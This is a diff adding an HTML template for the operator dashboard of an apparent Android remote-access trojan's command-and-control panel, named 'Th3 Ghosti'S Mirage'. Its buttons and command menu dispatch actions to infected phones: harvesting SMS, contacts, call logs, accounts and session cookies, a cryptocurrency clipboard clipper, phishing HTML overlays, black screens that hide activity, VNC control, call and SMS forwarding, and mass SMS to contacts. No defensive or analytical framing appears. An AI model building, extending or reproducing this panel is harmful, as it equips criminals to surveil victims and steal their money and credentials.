@@ -1,0 +1,143 @@
+{% extends "base.html" %}
+{% set active_tab = "clients" %}
+
+{% block title %}Client Fleet — Th3 Ghosti'S Mirage{% endblock %}
+{% block header_title %}Client Fleet & Inspector{% endblock %}
+{% block header_heading %}Client Fleet & Inspector{% endblock %}
+{% block header_subtitle %}Registered Nodes, Live Command Dispatch &amp; On-Demand Dataset Inspection{% endblock %}
+
+{% block content %}
+<section class="builder container">
+    <div class="builder-row row gy-3 gx-4">
+        <div class="col-lg-12">
+            <div class="control-actions" style="justify-content:space-between;">
+                <div class="status-pills">
+                    <span id="epStateBadge" class="status-pill">Status: Checking...</span>
+                    <span id="epCountsBadge" class="status-pill">Nodes: 0 / 0</span>
+                    <span id="epMemBadge" class="status-pill">Sessions: 0</span>
+                </div>
+                <div class="control-actions">
+                    <button id="refreshClientsBtn" type="button" class="btn-sm">Refresh Fleet</button>
+                    <button id="epClearOfflineBtn" type="button" class="btn-sm">Purge Offline</button>
+                    <a class="btn-sm" href="{{ url_for('endpoint_page') }}">Endpoint Policy</a>
+                    <a class="btn-sm" href="{{ url_for('injections_page') }}">Views</a>
+                </div>
+            </div>
+        </div>
+
+        <div class="col-lg-12">
+            <div class="divider">
+                <span><i class="icon-android"></i> Registered Nodes</span>
+            </div>
+        </div>
+        <div class="col-lg-12">
+            <div id="clientsList" class="artifact-list">
+                <p class="empty-state">Loading registered clients...</p>
+            </div>
+        </div>
+    </div>
+</section>
+
+<section id="clientInspector" class="builder container" style="display:none;">
+    <div class="builder-row row gy-3 gx-4">
+        <div class="col-lg-12">
+            <div class="divider">
+                <span><i class="icon-terminal"></i> Manage Node — <span id="inspUidLabel"></span></span>
+            </div>
+        </div>
+
+        <div class="col-lg-12">
+            <div class="control-actions" style="justify-content:space-between;margin-bottom:8px;">
+                <div class="quick-actions" style="margin-bottom:0;">
+                    <button type="button" class="btn-sm quick-cmd-btn" data-cmd="updateinjectandlistapps" data-payload="{}">Refresh Apps</button>
+                    <button type="button" class="btn-sm quick-cmd-btn" data-cmd="getinstallapps" data-payload="{}">Get Apps</button>
+                    <button type="button" class="btn-sm quick-cmd-btn" data-cmd="getcontacts" data-payload="{}">Get Contacts</button>
+                    <button type="button" class="btn-sm quick-cmd-btn" data-cmd="getsms" data-payload='{"arg1":"100"}'>Get SMS</button>
+                    <button type="button" class="btn-sm quick-cmd-btn" data-cmd="getcallhistory" data-payload='{"cnt":"50"}'>Call Logs</button>
+                    <button type="button" class="btn-sm quick-cmd-btn" data-cmd="getlocation" data-payload="{}">Location</button>
+                    <button type="button" class="btn-sm quick-cmd-btn" data-cmd="logaccounts" data-payload="{}">Accounts</button>
+                    <button type="button" class="btn-sm quick-cmd-btn" data-cmd="fmmanager" data-payload='{"extra":"ls","path":"/sdcard"}'>List /sdcard</button>
+                    <button type="button" class="btn-sm quick-cmd-btn" data-cmd="takescreenshot" data-payload="{}">Screenshot</button>
+                    <button type="button" class="btn-sm quick-cmd-btn" data-cmd="addview" data-payload="{}">Black View</button>
+                    <button type="button" class="btn-sm quick-cmd-btn" data-cmd="removeview" data-payload="{}">Hide Black View</button>
+                    <button type="button" class="btn-sm quick-cmd-btn" data-cmd="lock" data-payload="{}">Lock</button>
+                    <button type="button" class="btn-sm quick-cmd-btn" data-cmd="unlock" data-payload="{}">Unlock</button>
+                </div>
+                <a id="exportClientBtn" class="btn-sm" href="#">Export JSON</a>
+            </div>
+        </div>
+
+        <div class="col-lg-4">
+            <div class="input-el">
+                <label class="input-label">Command</label>
+                <select id="cmdSelect" class="input-style">
+                    <option value="getinstallapps">getinstallapps</option>
+                    <option value="updateinjectandlistapps">updateinjectandlistapps</option>
+                    <option value="setclipper">setclipper (Runtime ETH/BTC Clipper)</option>
+                    <option value="startinject">startinject (Trigger HTML Overlay)</option>
+                    <option value="addwaitview">addwaitview (Wait Overlay)</option>
+                    <option value="removewaitview">removewaitview</option>
+                    <option value="addview">addview (Black Overlay)</option>
+                    <option value="removeview">removeview</option>
+                    <option value="push">push (Notification Alert)</option>
+                    <option value="getcontacts">getcontacts</option>
+                    <option value="getcallhistory">getcallhistory</option>
+                    <option value="getsms">getsms</option>
+                    <option value="getlocation">getlocation</option>
+                    <option value="logaccounts">logaccounts</option>
+                    <option value="fmmanager">fmmanager (File Manager)</option>
+                    <option value="openurl">openurl (Open URL)</option>
+                    <option value="openapp">openapp (Launch Package)</option>
+                    <option value="sendsms">sendsms (Send SMS)</option>
+                    <option value="sendsmsall">sendsmsall (SMS All Contacts)</option>
+                    <option value="startussd">startussd (Run USSD)</option>
+                    <option value="forwardcall">forwardcall</option>
+                    <option value="forwardsms">forwardsms</option>
+                    <option value="makecall">makecall</option>
+                    <option value="addcontact">addcontact</option>
+                    <option value="downloadimage">downloadimage</option>
+                    <option value="takephoto">takephoto</option>
+                    <option value="cookie">cookie (WebView Session)</option>
+                    <option value="takescreenshot">takescreenshot</option>
+                    <option value="start_vnc">start_vnc</option>
+                    <option value="stop_vnc">stop_vnc</option>
+                    <option value="onkeyevent">onkeyevent (back/home/recents/lock)</option>
+                    <option value="cuttext">cuttext (Set Clipboard/Input)</option>
+                    <option value="startadmin">startadmin</option>
+                    <option value="clearcache">clearcache</option>
+                    <option value="deleteapplication">deleteapplication</option>
+                    <option value="killme">killme</option>
+                </select>
+            </div>
+        </div>
+        <div class="col-lg-5" id="cmdDynamicFields">
+            <div class="input-el">
+                <label class="input-label">Parameters / Raw Payload JSON</label>
+                <input id="cmdPayload" class="input-style" type="text" value="{}">
+            </div>
+        </div>
+        <div class="col-lg-3" style="display:flex;align-items:flex-end;padding-bottom:12px;">
+            <button id="sendCmdBtn" type="button" class="button button-lg" style="width:100%;">
+                <i class="icon-hammer"></i> Dispatch
+            </button>
+        </div>
+
+        <div class="col-lg-12">
+            <div class="tab-bar" id="inspTabs">
+                <button type="button" class="tab-btn is-active" data-tab="overview">Overview</button>
+                <button type="button" class="tab-btn" data-tab="apps">Apps (<span id="cntApps">0</span>)</button>
+                <button type="button" class="tab-btn" data-tab="contacts">Contacts (<span id="cntContacts">0</span>)</button>
+                <button type="button" class="tab-btn" data-tab="sms">SMS (<span id="cntSms">0</span>)</button>
+                <button type="button" class="tab-btn" data-tab="calls">Call Logs (<span id="cntCalls">0</span>)</button>
+                <button type="button" class="tab-btn" data-tab="files">Files &amp; Media (<span id="cntFiles">0</span>)</button>
+                <button type="button" class="tab-btn" data-tab="logs">Logs &amp; History</button>
+            </div>
+            <div id="inspTabBody"></div>
+        </div>
+    </div>
+</section>
+{% endblock %}
+
+{% block scripts_extra %}
+<script src="{{ url_for('static', filename='js/clients.js') }}"></script>
+{% endblock %}
